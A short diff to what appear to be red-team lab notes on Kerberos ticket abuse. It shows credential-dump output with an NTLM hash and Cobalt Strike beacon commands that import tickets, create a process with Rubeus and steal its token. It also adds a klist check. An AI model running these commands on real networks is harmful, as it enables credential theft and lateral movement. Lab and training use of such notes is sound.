@@ -59,7 +59,7 @@ domain	: CONTOSO
 program	: C:\Windows\system32\cmd.exe
 impers.	: no
 NTLM	: fc525c9683e8fe067095ba2ddc971889
-  |  PID  1188 <<<<< THIS IS IMPORTANT
+  |  PID  1188 <<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<< THIS IS IMPORTANT will be used in the next command
   |  TID  7032
 [...]
 
@@ -116,6 +116,8 @@ beacon> kerberos_ticket_use C:\Users\Attacker\Desktop\rsteel.kirbi
 # This basically does what the above first 2 commands do but in 1 (Rubeus will print out a process ID use it in the steal_token PID command)
 beacon> execute-assembly C:\Tools\Rubeus\Rubeus\bin\Release\Rubeus.exe createnetonly /program:C:\Windows\notepad.exe /username:rsteel /domain:CONTOSO.COM /password:FakePass /ticket:[TGT]
 beacon> steal_token PID
+
+beacon> run klist
 ```
 
 4. To purge tickets:
